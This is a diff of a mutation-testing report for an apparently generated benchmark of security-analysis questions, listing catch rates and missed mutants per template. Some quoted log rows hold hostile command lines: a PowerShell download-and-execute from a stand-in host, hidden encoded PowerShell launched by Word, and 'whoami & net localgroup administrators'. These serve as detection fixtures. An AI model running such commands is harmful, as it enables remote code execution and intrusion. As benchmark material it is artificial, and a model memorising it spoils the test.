@@ -19,62 +19,56 @@ claim visible (one of twelve spray attempts with a different source IP, a shifte
 on a row whose outcome no answer depends on): the result is still a valid PBQ, so no text-only check can flag it; they
 are counted in the raw rate only.
 
-**Load-bearing: 1995/2008 caught (99.4%).** By kind: key 100.0% (930/930); ip 100.0% (45/45); timestamp 100.0% (13/13); status – (0/0); rule – (0/0); name 100.0% (49/49); line 98.6% (138/140); evidence 95.6% (239/250); fact 100.0% (581/581).
+**Load-bearing: 2001/2008 caught (99.7%).** By kind: key 100.0% (930/930); ip 100.0% (42/42); timestamp 100.0% (13/13); status – (0/0); rule – (0/0); name 100.0% (49/49); line 98.6% (137/139); evidence 98.0% (249/254); fact 100.0% (581/581).
 
-**Raw (all mutants): 3898/5259 caught (74.1%).** By kind: key 100.0% (930/930); ip 50.3% (273/543); timestamp 83.6% (500/598); status 26.7% (24/90); rule 91.1% (82/90); name 44.4% (271/611); line 89.1% (797/895); evidence 47.7% (438/918); fact 99.8% (583/584).
+**Raw (all mutants): 3965/5259 caught (75.4%).** By kind: key 100.0% (930/930); ip 49.7% (270/543); timestamp 83.6% (500/598); status 26.7% (24/90); rule 91.1% (82/90); name 44.5% (272/611); line 88.7% (794/895); evidence 55.6% (510/918); fact 99.8% (583/584).
 
 Cells: raw caught/applied (load-bearing caught/load-bearing).
 
 | Template | key | ip | timestamp | status | rule | name | line | evidence | fact |
 |---|---|---|---|---|---|---|---|---|---|
-| siem-auth | 30/30 (30/30) | 5/30 | 29/30 (4/4) | – | – | 5/30 | 27/30 (4/4) | 16/30 (10/11) | 30/30 (30/30) |
-| siem-beacon | 30/30 (30/30) | 14/30 | 30/30 | – | – | 24/30 (24/24) | 29/30 (2/2) | 13/30 (6/6) | 30/30 (30/30) |
-| siem-dns | 30/30 (30/30) | 23/30 | 30/30 | – | – | 27/30 (4/4) | 29/30 (5/5) | 20/30 (2/2) | 30/30 (30/30) |
-| recon-nmap | 30/30 (30/30) | 30/30 | – | – | – | 0/30 | 30/30 | 6/30 (3/7) | 30/30 (30/30) |
+| siem-auth | 30/30 (30/30) | 5/30 | 29/30 (4/4) | – | – | 5/30 | 27/30 (4/4) | 18/30 (11/11) | 30/30 (30/30) |
+| siem-beacon | 30/30 (30/30) | 14/30 | 30/30 | – | – | 24/30 (24/24) | 29/30 (2/2) | 14/30 (6/6) | 30/30 (30/30) |
+| siem-dns | 30/30 (30/30) | 23/30 | 30/30 | – | – | 27/30 (4/4) | 29/30 (5/5) | 23/30 (2/2) | 30/30 (30/30) |
+| recon-nmap | 30/30 (30/30) | 30/30 | – | – | – | 0/30 | 30/30 | 10/30 (7/7) | 30/30 (30/30) |
 | recon-scan | 30/30 (30/30) | 17/30 | 29/30 | – | 26/30 | – | 25/30 | 12/30 (2/2) | 30/30 (29/29) |
-| recon-surface | 30/30 (30/30) | 0/30 | – | – | – | 26/30 | 24/30 (15/15) | 23/30 (22/23) | – |
-| win-ps | 30/30 (30/30) | 21/21 (21/21) | 30/30 | – | – | 18/30 | 30/30 (3/3) | 9/30 (4/4) | 30/30 (30/30) |
-| win-service | 30/30 (30/30) | – | 30/30 | – | – | 0/30 | 29/30 | 8/30 (2/2) | 30/30 (30/30) |
-| win-proc | 30/30 (30/30) | – | 0/30 | – | – | 13/30 | 25/30 | 15/30 | – |
-| vuln-triage | 30/30 (30/30) | – | – | – | – | 17/30 | 27/30 (1/1) | 18/30 (13/13) | 30/30 (30/30) |
+| recon-surface | 30/30 (30/30) | 0/30 | – | – | – | 26/30 | 24/30 (15/15) | 25/30 (23/23) | – |
+| win-ps | 30/30 (30/30) | 21/21 (21/21) | 30/30 | – | – | 18/30 | 30/30 (3/3) | 11/30 (4/4) | 30/30 (30/30) |
+| win-service | 30/30 (30/30) | – | 30/30 | – | – | 0/30 | 29/30 | 11/30 (2/2) | 30/30 (30/30) |
+| win-proc | 30/30 (30/30) | – | 0/30 | – | – | 13/30 | 25/30 | 17/30 | – |
+| vuln-triage | 30/30 (30/30) | – | – | – | – | 17/30 | 27/30 (1/1) | 21/30 (13/13) | 30/30 (30/30) |
 | vuln-cvss | 30/30 (30/30) | – | – | – | – | – | 25/30 (8/10) | 22/30 (22/25) | – |
-| vuln-cred | 30/30 (30/30) | – | – | – | – | 0/30 | 26/30 | 14/30 | – |
+| vuln-cred | 30/30 (30/30) | – | – | – | – | 0/30 | 22/30 | 16/30 | – |
 | vuln-controls | 30/30 (30/30) | – | – | – | – | 21/21 (21/21) | 28/30 (25/25) | 24/30 (24/24) | 18/18 (18/18) |
 | intel-attack | 30/30 (30/30) | 24/24 | – | – | – | 6/30 | 24/28 | 5/28 (2/2) | 24/24 (24/24) |
-| intel-feed | 30/30 (30/30) | 24/30 (19/19) | 30/30 | – | – | 29/30 | 29/30 (5/5) | 17/30 (6/6) | 30/30 (30/30) |
-| intel-actor | 30/30 (30/30) | – | 13/20 | – | – | 0/20 | 20/20 | 0/20 | – |
-| ir-p0 | 30/30 (30/30) | – | 15/30 | – | – | 5/30 | 20/30 | 17/30 (7/7) | 30/30 (30/30) |
-| ir-cloud | 30/30 (30/30) | 10/30 | 30/30 (6/6) | – | – | 14/30 | 30/30 (5/5) | 12/30 (8/8) | 29/30 (29/29) |
-| ir-metrics | 30/30 (30/30) | – | 12/30 | – | – | – | 23/30 (15/15) | 21/30 (13/13) | – |
-| fw-rules | 30/30 (30/30) | 13/30 | 29/30 | – | 26/30 | – | 28/30 | 6/30 (6/7) | 30/30 (30/30) |
-| fw-egress | 30/30 (30/30) | 6/30 | 28/30 | – | 30/30 | – | 28/30 (1/1) | 8/30 (1/1) | 29/29 (28/28) |
-| fw-segment | 30/30 (30/30) | 14/27 (5/5) | 9/24 | – | – | – | 21/27 (7/7) | 9/30 (4/4) | – |
+| intel-feed | 30/30 (30/30) | 21/30 (16/16) | 30/30 | – | – | 30/30 | 30/30 (4/4) | 22/30 (10/10) | 30/30 (30/30) |
+| intel-actor | 30/30 (30/30) | – | 13/20 | – | – | 0/20 | 20/20 | 4/20 | – |
+| ir-p0 | 30/30 (30/30) | – | 15/30 | – | – | 5/30 | 20/30 | 22/30 (7/7) | 30/30 (30/30) |
+| ir-cloud | 30/30 (30/30) | 10/30 | 30/30 (6/6) | – | – | 14/30 | 30/30 (5/5) | 14/30 (8/8) | 29/30 (29/29) |
+| ir-metrics | 30/30 (30/30) | – | 12/30 | – | – | – | 23/30 (15/15) | 23/30 (13/13) | – |
+| fw-rules | 30/30 (30/30) | 13/30 | 29/30 | – | 26/30 | – | 28/30 | 12/30 (6/7) | 30/30 (30/30) |
+| fw-egress | 30/30 (30/30) | 6/30 | 28/30 | – | 30/30 | – | 28/30 (1/1) | 9/30 (1/1) | 29/29 (28/28) |
+| fw-segment | 30/30 (30/30) | 14/27 (5/5) | 9/24 | – | – | – | 21/27 (7/7) | 19/30 (4/4) | – |
 | malware-sandbox | 30/30 (30/30) | 17/30 | 24/24 | – | – | 11/30 | 24/30 | 17/30 (6/6) | 30/30 (30/30) |
-| mal-ransom | 30/30 (30/30) | 15/30 | 30/30 (3/3) | – | – | 25/30 | 29/30 (2/2) | 16/30 (8/8) | 30/30 (30/30) |
-| mal-static | 30/30 (30/30) | – | – | – | – | 3/3 | 23/30 (4/4) | 11/30 (1/1) | – |
+| mal-ransom | 30/30 (30/30) | 15/30 | 30/30 (3/3) | – | – | 25/30 | 29/30 (2/2) | 18/30 (8/8) | 30/30 (30/30) |
+| mal-static | 30/30 (30/30) | – | – | – | – | 3/3 | 23/30 (4/4) | 12/30 (1/1) | – |
 | phish-headers | 30/30 (30/30) | 8/30 | 29/30 | 0/30 | – | 15/30 | 26/30 | 22/30 (20/20) | 30/30 (30/30) |
-| phish-attach | 30/30 (30/30) | – | 16/20 | – | – | 12/30 | 26/30 | 11/30 | – |
-| phish-url | 30/30 (30/30) | – | – | – | – | 0/7 | 30/30 (26/26) | 27/30 (24/24) | – |
+| phish-attach | 30/30 (30/30) | – | 16/20 | – | – | 12/30 | 26/30 | 19/30 | – |
+| phish-url | 30/30 (30/30) | – | – | – | – | 0/7 | 30/30 (26/26) | 28/30 (24/24) | – |
 | web-attacks | 30/30 (30/30) | 6/30 | 29/30 | 7/30 | – | 0/20 | 27/30 | 14/30 (5/5) | 22/22 (22/22) |
-| web-remed | 30/30 (30/30) | 11/21 | – | – | – | – | 10/10 (10/10) | 18/30 (18/19) | 11/11 (11/11) |
+| web-remed | 30/30 (30/30) | 11/21 | – | – | – | – | 10/10 (10/10) | 19/30 (18/19) | 11/11 (11/11) |
 | web-idor | 30/30 (30/30) | 15/30 | 28/30 | 17/30 | – | – | 25/30 | 7/30 | 30/30 (30/30) |
 
 ## Load-bearing misses (every one)
 
 | Template | Kind | Code | Mutation |
 |---|---|---|---|
-| siem-auth | evidence | `siem-auth@5/1/2` | task src: evidence A:13 moved to A:18 |
-| recon-nmap | evidence | `recon-nmap@4/3/2` | task filtered: evidence A:2 moved to A:23 |
-| recon-nmap | evidence | `recon-nmap@4/4/1` | task cred: evidence A:20 moved to A:37 |
-| recon-nmap | evidence | `recon-nmap@4/7/3` | task filtered: evidence A:2 moved to A:13 |
-| recon-nmap | evidence | `recon-nmap@4/9/1` | task cred: evidence A:28 moved to A:29 |
-| recon-surface | evidence | `recon-surface@4/8/1` | task fix: evidence A:3 moved to A:8 |
 | vuln-cvss | line | `vuln-cvss@4/8/1` | A:1 replaced by a copy of A:11 |
 | vuln-cvss | line | `vuln-cvss@4/10/2` | A:1 replaced by a copy of A:11 |
 | vuln-cvss | evidence | `vuln-cvss@4/4/1` | task group: evidence A:1 moved to A:11 |
 | vuln-cvss | evidence | `vuln-cvss@4/9/1` | task group: evidence A:1 moved to A:11 |
 | vuln-cvss | evidence | `vuln-cvss@4/9/3` | task group: evidence A:1 moved to A:2 |
-| fw-rules | evidence | `fw-rules@3/4/2` | task culprit: evidence C:4 moved to C:14 |
+| fw-rules | evidence | `fw-rules@4/4/2` | task culprit: evidence C:4 moved to C:14 |
 | web-remed | evidence | `web-remed@4/3/1` | task interim: evidence A:5 moved to A:4 |
 
 ## Sample neutral misses (up to 2 per template and kind)
@@ -90,50 +84,50 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | siem-auth | line | `siem-auth@5/4/3` | A:25 replaced by a copy of A:24 |
 | siem-auth | evidence | `siem-auth@5/2/1` | task tech: evidence A:6 moved to A:13 |
 | siem-auth | evidence | `siem-auth@5/3/1` | task tech: evidence A:8 moved to A:14 |
-| siem-beacon | ip | `siem-beacon@4/1/2` | A:21: 2025-09-01 11:23:31  fw-branch  172.20.4.139  172.20.4.196    9102   TCP    468        500 => 2025-09-01 11:23:31  fw-branch  172.20.4.217  172.20.4.196    9102   TCP    468        500 |
-| siem-beacon | ip | `siem-beacon@4/1/3` | A:5: 2025-09-01T12:08:30+01:00  fw-branch  172.20.4.228  172.20.4.97     8443   TCP    1165       1282 => 2025-09-01T12:08:30+01:00  fw-branch  172.20.4.17  172.20.4.97     8443   TCP    1165       12 |
-| siem-beacon | name | `siem-beacon@4/2/2` | B:8: 192.0.2.63                Public NTP pool server (time.example.com) => 192.0.2.63                Public NTP pool server (time.example.comx) |
-| siem-beacon | name | `siem-beacon@4/3/2` | B:8: 198.51.100.48                   Public NTP pool server (time.example.com) => 198.51.100.48                   Public NTP pool server (time.example.comx) |
-| siem-beacon | line | `siem-beacon@4/3/3` | A:7 replaced by a copy of A:8 |
-| siem-beacon | evidence | `siem-beacon@4/1/1` | task interval: evidence A:14 moved to A:1 |
-| siem-beacon | evidence | `siem-beacon@4/1/2` | task host: evidence A:20 moved to A:15 |
-| siem-dns | ip | `siem-dns@4/2/3` | A:7: 2025-07-02T13:09:52Z       dns-hq      172.20.4.212  xquqfquq                                                           A      NXDOMAIN => 2025-07-02T13:09:52Z       dns-hq      172.20.4.251  xqu |
-| siem-dns | ip | `siem-dns@4/4/3` | B:6: 192.168.50.128              WS-MKT-128 (staff workstation) => 192.168.50.167              WS-MKT-128 (staff workstation) |
-| siem-dns | name | `siem-dns@4/3/2` | A:16: 2025-07-28T08:26:31Z  dns-branch  10.10.20.221  ce7e2aeca4fc2feacc39e.diag.os-vendor.test                             A     NOERROR => 2025-07-28T08:26:31Z  dns-branch  10.10.20.221  ce7e2aeca4f |
-| siem-dns | name | `siem-dns@4/6/2` | A:19: 2025-08-15T08:24:41Z  dns-branch  172.20.4.96   a6a094aacd4c874af03ec526234b0f30.lookup.edr-cloud.example.net          A     NOERROR => 2025-08-15T08:24:41Z  dns-branch  172.20.4.96   a6a094aacd |
-| siem-dns | line | `siem-dns@4/10/2` | A:21 replaced by a copy of A:20 |
-| siem-dns | evidence | `siem-dns@4/1/1` | task domain: evidence A:14 moved to A:1 |
-| siem-dns | evidence | `siem-dns@4/1/2` | task host: evidence A:15 moved to A:18 |
-| recon-nmap | name | `recon-nmap@4/1/1` | A:20: Nmap scan report for web09.corp.example (172.20.4.245) => Nmap scan report for web09.corp.examplex (172.20.4.245) |
-| recon-nmap | name | `recon-nmap@4/1/2` | B:4: sql07.corp.example  172.20.4.101  database server  1433/tcp, 135/tcp, 3389/tcp => sql07.corp.examplex  172.20.4.101  database server  1433/tcp, 135/tcp, 3389/tcp |
-| recon-nmap | evidence | `recon-nmap@4/1/1` | task insecure: evidence A:24 moved to A:1 |
-| recon-nmap | evidence | `recon-nmap@4/1/2` | task db: evidence A:17 moved to A:27 |
-| recon-scan | ip | `recon-scan@4/1/3` | A:6: Feb 18 12:09:28 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.128 DST=172.20.4.104 LEN=60 TTL=64 PROTO=TCP SPT=56496 DPT=9102 SYN => Feb 18 12:09:28 fw-core kernel: ACCEPT: IN=eth1 OUT=et |
-| recon-scan | ip | `recon-scan@4/2/1` | A:3: Sep 22 09:17:09 fw-core kernel: DROP: IN=eth0 OUT=eth2 SRC=192.0.2.123 DST=172.20.4.189 LEN=60 TTL=49 PROTO=TCP SPT=45910 DPT=3389 SYN => Sep 22 09:17:09 fw-core kernel: DROP: IN=eth0 OUT=eth2 SR |
-| recon-scan | timestamp | `recon-scan@4/10/2` | A:21: Jun 18 15:06:22 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.66 DST=172.20.4.167 LEN=60 TTL=128 PROTO=TCP SPT=45778 DPT=443 SYN => Jun 18 22:06:22 fw-core kernel: ACCEPT: IN=eth1 OUT=et |
-| recon-scan | rule | `recon-scan@4/2/1` | A:11: Sep 22 09:17:21 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.42 DST=172.20.4.96 LEN=60 TTL=64 PROTO=TCP SPT=45816 DPT=9102 SYN => Sep 22 09:17:21 fw-core kernel: DROP: IN=eth1 OUT=eth2  |
-| recon-scan | rule | `recon-scan@4/2/2` | A:5: Feb 19 14:08:19 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.42 DST=172.20.4.50 LEN=60 TTL=64 PROTO=TCP SPT=57844 DPT=9102 SYN => Feb 19 14:08:19 fw-core kernel: DROP: IN=eth1 OUT=eth2 S |
-| recon-scan | line | `recon-scan@4/1/3` | A:22 replaced by a copy of A:19 |
-| recon-scan | line | `recon-scan@4/7/3` | C:9 replaced by a copy of C:5 |
-| recon-scan | evidence | `recon-scan@4/1/2` | task source: evidence A:11 moved to A:21 |
-| recon-scan | evidence | `recon-scan@4/1/3` | task benign: evidence A:28 moved to A:16 |
-| recon-surface | ip | `recon-surface@4/1/1` | A:3: intranet-gw.meridianretail.example  A      203.0.113.196                          resolves  CT log       2024-05-12 => intranet-gw.meridianretail.example  A      203.0.113.235                     |
-| recon-surface | ip | `recon-surface@4/1/2` | A:10: grafana.meridianretail.example      A      203.0.113.98                           resolves  CT log       2024-11-29 => grafana.meridianretail.example      A      203.0.113.137                    |
-| recon-surface | name | `recon-surface@4/1/2` | A:3: temp-upload.meridianretail.example  A      203.0.113.100                          resolves  CT log       2024-09-08 => temp-upload.meridianretail.examplex  A      203.0.113.100                    |
-| recon-surface | name | `recon-surface@4/3/2` | A:4: dev-test.northwind-health.example     A      203.0.113.148                                  resolves  Passive DNS  2025-07-09 => dev-test.northwind-health.examplex     A      203.0.113.148        |
-| recon-surface | line | `recon-surface@4/1/1` | A:3 replaced by a copy of A:9 |
-| recon-surface | line | `recon-surface@4/1/3` | A:3 replaced by a copy of A:6 |
-| recon-surface | evidence | `recon-surface@4/3/2` | task sources: evidence A:4 moved to A:8 |
-| recon-surface | evidence | `recon-surface@4/4/1` | task authorize: evidence A:4 moved to A:9 |
+| siem-beacon | ip | `siem-beacon@5/1/2` | A:21: 2025-09-01 11:23:31  fw-branch  172.20.4.139  172.20.4.196    9102   TCP    468        500 => 2025-09-01 11:23:31  fw-branch  172.20.4.217  172.20.4.196    9102   TCP    468        500 |
+| siem-beacon | ip | `siem-beacon@5/1/3` | A:5: 2025-09-01T12:08:30+01:00  fw-branch  172.20.4.228  172.20.4.97     8443   TCP    1165       1282 => 2025-09-01T12:08:30+01:00  fw-branch  172.20.4.17  172.20.4.97     8443   TCP    1165       12 |
+| siem-beacon | name | `siem-beacon@5/2/2` | B:8: 192.0.2.63                Public NTP pool server (time.example.com) => 192.0.2.63                Public NTP pool server (time.example.comx) |
+| siem-beacon | name | `siem-beacon@5/3/2` | B:8: 198.51.100.48                   Public NTP pool server (time.example.com) => 198.51.100.48                   Public NTP pool server (time.example.comx) |
+| siem-beacon | line | `siem-beacon@5/3/3` | A:7 replaced by a copy of A:8 |
+| siem-beacon | evidence | `siem-beacon@5/1/2` | task host: evidence A:20 moved to A:15 |
+| siem-beacon | evidence | `siem-beacon@5/1/3` | task signal: evidence A:27 moved to A:16 |
+| siem-dns | ip | `siem-dns@5/2/3` | A:7: 2025-07-02T13:09:52Z       dns-hq      172.20.4.212  xquqfquq                                                           A      NXDOMAIN => 2025-07-02T13:09:52Z       dns-hq      172.20.4.251  xqu |
+| siem-dns | ip | `siem-dns@5/4/3` | B:6: 192.168.50.128              WS-MKT-128 (staff workstation) => 192.168.50.167              WS-MKT-128 (staff workstation) |
+| siem-dns | name | `siem-dns@5/3/2` | A:16: 2025-07-28T08:26:31Z  dns-branch  10.10.20.221  ce7e2aeca4fc2feacc39e.diag.os-vendor.test                             A     NOERROR => 2025-07-28T08:26:31Z  dns-branch  10.10.20.221  ce7e2aeca4f |
+| siem-dns | name | `siem-dns@5/6/2` | A:19: 2025-08-15T08:24:41Z  dns-branch  172.20.4.96   a6a094aacd4c874af03ec526234b0f30.lookup.edr-cloud.example.net          A     NOERROR => 2025-08-15T08:24:41Z  dns-branch  172.20.4.96   a6a094aacd |
+| siem-dns | line | `siem-dns@5/10/2` | A:21 replaced by a copy of A:20 |
+| siem-dns | evidence | `siem-dns@5/1/2` | task host: evidence A:15 moved to A:18 |
+| siem-dns | evidence | `siem-dns@5/3/2` | task benign: evidence A:18 moved to A:14 |
+| recon-nmap | name | `recon-nmap@5/1/1` | A:20: Nmap scan report for web09.corp.example (172.20.4.245) => Nmap scan report for web09.corp.examplex (172.20.4.245) |
+| recon-nmap | name | `recon-nmap@5/1/2` | B:4: sql07.corp.example  172.20.4.101  database server  1433/tcp, 135/tcp, 3389/tcp => sql07.corp.examplex  172.20.4.101  database server  1433/tcp, 135/tcp, 3389/tcp |
+| recon-nmap | evidence | `recon-nmap@5/1/1` | task insecure: evidence A:24 moved to A:1 |
+| recon-nmap | evidence | `recon-nmap@5/1/2` | task db: evidence A:17 moved to A:27 |
+| recon-scan | ip | `recon-scan@5/1/3` | A:6: Feb 18 12:09:28 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.128 DST=172.20.104.104 LEN=60 TTL=64 PROTO=TCP SPT=56496 DPT=9102 SYN => Feb 18 12:09:28 fw-core kernel: ACCEPT: IN=eth1 OUT= |
+| recon-scan | ip | `recon-scan@5/2/1` | A:3: Sep 22 09:17:09 fw-core kernel: DROP: IN=eth0 OUT=eth2 SRC=192.0.2.123 DST=172.20.104.189 LEN=60 TTL=49 PROTO=TCP SPT=45910 DPT=3389 SYN => Sep 22 09:17:09 fw-core kernel: DROP: IN=eth0 OUT=eth2  |
+| recon-scan | timestamp | `recon-scan@5/10/2` | A:21: Jun 18 15:06:22 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.66 DST=172.20.104.167 LEN=60 TTL=128 PROTO=TCP SPT=45778 DPT=443 SYN => Jun 18 22:06:22 fw-core kernel: ACCEPT: IN=eth1 OUT= |
+| recon-scan | rule | `recon-scan@5/2/1` | A:11: Sep 22 09:17:21 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.42 DST=172.20.104.96 LEN=60 TTL=64 PROTO=TCP SPT=45816 DPT=9102 SYN => Sep 22 09:17:21 fw-core kernel: DROP: IN=eth1 OUT=eth |
+| recon-scan | rule | `recon-scan@5/2/2` | A:5: Feb 19 14:08:19 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.20.4.42 DST=172.20.104.50 LEN=60 TTL=64 PROTO=TCP SPT=57844 DPT=9102 SYN => Feb 19 14:08:19 fw-core kernel: DROP: IN=eth1 OUT=eth2 |
+| recon-scan | line | `recon-scan@5/1/3` | A:22 replaced by a copy of A:19 |
+| recon-scan | line | `recon-scan@5/7/3` | C:9 replaced by a copy of C:5 |
+| recon-scan | evidence | `recon-scan@5/1/2` | task source: evidence A:11 moved to A:21 |
+| recon-scan | evidence | `recon-scan@5/1/3` | task benign: evidence A:28 moved to A:16 |
+| recon-surface | ip | `recon-surface@5/1/1` | A:3: intranet-gw.meridianretail.example  A      203.0.113.196                          resolves  CT log       2024-05-12 => intranet-gw.meridianretail.example  A      203.0.113.235                     |
+| recon-surface | ip | `recon-surface@5/1/2` | A:10: grafana.meridianretail.example      A      203.0.113.98                           resolves  CT log       2024-11-29 => grafana.meridianretail.example      A      203.0.113.137                    |
+| recon-surface | name | `recon-surface@5/1/2` | A:3: temp-upload.meridianretail.example  A      203.0.113.100                          resolves  CT log       2024-09-08 => temp-upload.meridianretail.examplex  A      203.0.113.100                    |
+| recon-surface | name | `recon-surface@5/3/2` | A:4: dev-test.northwind-health.example     A      203.0.113.148                                  resolves  Passive DNS  2025-07-09 => dev-test.northwind-health.examplex     A      203.0.113.148        |
+| recon-surface | line | `recon-surface@5/1/1` | A:3 replaced by a copy of A:9 |
+| recon-surface | line | `recon-surface@5/1/3` | A:3 replaced by a copy of A:6 |
+| recon-surface | evidence | `recon-surface@5/3/2` | task sources: evidence A:4 moved to A:8 |
+| recon-surface | evidence | `recon-surface@5/4/1` | task authorize: evidence A:4 moved to A:9 |
 | win-ps | name | `win-ps@4/1/3` | A:11: 2025-11-07T10:02:16Z       WS-FIN-070  PowerShell  4104     rosa.haddad   ScriptBlock: IEX (New-Object Net.WebClient).DownloadString('http://assets-relay.test/s.ps1') => 2025-11-07T10:02:16Z     |
 | win-ps | name | `win-ps@4/2/1` | A:7: 2025-02-13 13:31:53  WS-HR-014  Security    4688     yusuf.kowalski  New process: powershell.exe \| Parent: WINWORD.EXE \| Cmd: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA |
-| win-ps | evidence | `win-ps@4/1/1` | task persist: evidence A:12 moved to A:1 |
 | win-ps | evidence | `win-ps@4/1/2` | task exec: evidence A:11 moved to A:23 |
-| win-service | name | `win-service@5/1/1` | B:8: 2025-12-15 11:51:22  4697     Service installed: PrintAgent \| File: C:\Users\Public\Libraries\printagent.exe \| Subject: priya.ibrahim => 2025-12-15 11:51:22  4697     Service installed: PrintAg |
-| win-service | name | `win-service@5/1/2` | A:9: ScanAssist   Auto       LocalSystem             Scan Assist Inc.       C:\Program Files\Scan Assist\Agent Core\scanagent.exe => ScanAssist   Auto       LocalSystem             Scan Assist Inc.    |
-| win-service | line | `win-service@5/8/1` | B:6 replaced by a copy of B:5 |
-| win-service | evidence | `win-service@5/1/1` | task signals: evidence A:4 moved to A:1 |
-| win-service | evidence | `win-service@5/1/2` | task service: evidence A:6 moved to A:7 |
+| win-ps | evidence | `win-ps@4/2/1` | task persist: evidence A:10 moved to A:6 |
+| win-service | name | `win-service@6/1/1` | B:8: 2025-12-15 11:51:22  4697     Service installed: PrintAgent \| File: C:\Users\Public\Libraries\printagent.exe \| Subject: priya.ibrahim => 2025-12-15 11:51:22  4697     Service installed: PrintAg |
+| win-service | name | `win-service@6/1/2` | A:9: ScanAssist   Auto       LocalSystem             Scan Assist Inc.       C:\Program Files\Scan Assist\Agent Core\scanagent.exe => ScanAssist   Auto       LocalSystem             Scan Assist Inc.    |
+| win-service | line | `win-service@6/8/1` | B:6 replaced by a copy of B:5 |
+| win-service | evidence | `win-service@6/1/2` | task service: evidence A:6 moved to A:7 |
+| win-service | evidence | `win-service@6/1/3` | task benign: evidence A:6 moved to A:5 |
 | win-proc | timestamp | `win-proc@5/1/1` | A:4: 600   2760  IIS APPPOOL\Portal  2025-02-11T12:39:37Z  C:\Windows\System32\cmd.exe                                cmd.exe /c whoami & net localgroup administrators => 600   2760  IIS APPPOOL\Porta |
 | win-proc | timestamp | `win-proc@5/1/2` | A:4: 440   5424  NETWORK SERVICE     2025-02-03T12:39:43Z  C:\Windows\System32\svchost.exe                               svchost.exe -k NetworkService -p => 440   5424  NETWORK SERVICE     2025-02-03T |
 | win-proc | name | `win-proc@5/2/1` | A:17: 7851  3606  nadia.duarte        2025-09-02T12:33:00Z  C:\Windows\System32\taskhostw.exe                          taskhostw.exe => 7851  3606  nadia.duartex        2025-09-02T12:33:00Z  C:\Window |
@@ -141,39 +135,37 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | win-proc | line | `win-proc@5/2/1` | A:16 replaced by a copy of A:7 |
 | win-proc | line | `win-proc@5/2/2` | A:10 replaced by a copy of A:7 |
 | win-proc | evidence | `win-proc@5/1/2` | task process: evidence A:5 moved to A:16 |
-| win-proc | evidence | `win-proc@5/2/2` | task benign: evidence A:3 moved to A:1 |
+| win-proc | evidence | `win-proc@5/3/1` | task technique: evidence A:7 moved to A:17 |
 | vuln-triage | name | `vuln-triage@4/1/2` | A:8: F-06  SRV-WIKI-17  Outdated Apache httpd (version banner)       CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L  7.3    Version banner  No => F-06  SRV-WIKI-24  Outdated Apache httpd (version banner |
 | vuln-triage | name | `vuln-triage@4/3/2` | C:4: F-06 SRV-WEB-06: installed package includes the vendor backported fix. Result: NOT VULNERABLE => F-06 SRV-WEB-13: installed package includes the vendor backported fix. Result: NOT VULNERABLE |
 | vuln-triage | line | `vuln-triage@4/1/2` | B:4 replaced by a copy of B:8 |
 | vuln-triage | line | `vuln-triage@4/3/3` | B:7 replaced by a copy of B:3 |
-| vuln-triage | evidence | `vuln-triage@4/1/1` | task rank: evidence B:5 moved to B:1 |
-| vuln-triage | evidence | `vuln-triage@4/3/3` | task rank: evidence B:7 moved to B:1 |
+| vuln-triage | evidence | `vuln-triage@4/4/1` | task plan: evidence B:6 moved to B:5 |
+| vuln-triage | evidence | `vuln-triage@4/4/2` | task first: evidence B:7 moved to B:5 |
 | vuln-cvss | line | `vuln-cvss@4/4/1` | A:5 replaced by a copy of A:11 |
 | vuln-cvss | line | `vuln-cvss@4/7/2` | A:3 replaced by a copy of A:11 |
 | vuln-cvss | evidence | `vuln-cvss@4/1/2` | task metrics: evidence A:10 moved to A:11 |
 | vuln-cvss | evidence | `vuln-cvss@4/4/2` | task metrics: evidence A:8 moved to A:11 |
-| vuln-cred | name | `vuln-cred@5/1/1` | B:6: web01.corp.example   policykit-1         0.105-33ubuntu0.3      0.105-33ubuntu0.7 => web01.corp.examplex   policykit-1         0.105-33ubuntu0.3      0.105-33ubuntu0.7 |
-| vuln-cred | name | `vuln-cred@5/1/2` | B:7: web02.corp.example   libc6               2.35-0ubuntu3.4         2.35-0ubuntu3.6 => web02.corp.examplex   libc6               2.35-0ubuntu3.4         2.35-0ubuntu3.6 |
-| vuln-cred | line | `vuln-cred@5/2/1` | A:4 replaced by a copy of A:3 |
-| vuln-cred | line | `vuln-cred@5/4/1` | A:6 replaced by a copy of A:4 |
-| vuln-cred | evidence | `vuln-cred@5/1/2` | task falsepos: evidence B:4 moved to B:8 |
-| vuln-cred | evidence | `vuln-cred@5/1/3` | task falsepos: evidence B:3 moved to B:8 |
-| vuln-controls | line | `vuln-controls@1/1/3` | C:3 replaced by a copy of C:4 |
-| vuln-controls | line | `vuln-controls@1/8/1` | C:3 replaced by a copy of C:4 |
-| vuln-controls | evidence | `vuln-controls@1/2/2` | task interim: evidence C:2 moved to C:4 |
-| vuln-controls | evidence | `vuln-controls@1/4/1` | task interimfn: evidence C:3 moved to C:4 |
-| intel-attack | name | `intel-attack@5/1/1` | A:3: 2025-04-21 16:32  Word launched hidden PowerShell that downloaded a script from files-share.example => 2025-04-21 16:32  Word launched hidden PowerShell that downloaded a script from files-share. |
-| intel-attack | name | `intel-attack@5/1/2` | A:6: 2025-04-21 18:19  An unsigned process read the memory of lsass.exe on the workstation => 2025-04-21 18:19  An unsigned process read the memory of lsass.exex on the workstation |
-| intel-attack | line | `intel-attack@5/2/3` | A:5 replaced by a copy of A:7 |
-| intel-attack | line | `intel-attack@5/4/3` | A:3 replaced by a copy of A:7 |
-| intel-attack | evidence | `intel-attack@5/1/2` | task tactic: evidence A:6 moved to A:4 |
-| intel-attack | evidence | `intel-attack@5/1/3` | task ioc: evidence B:6 moved to B:5 |
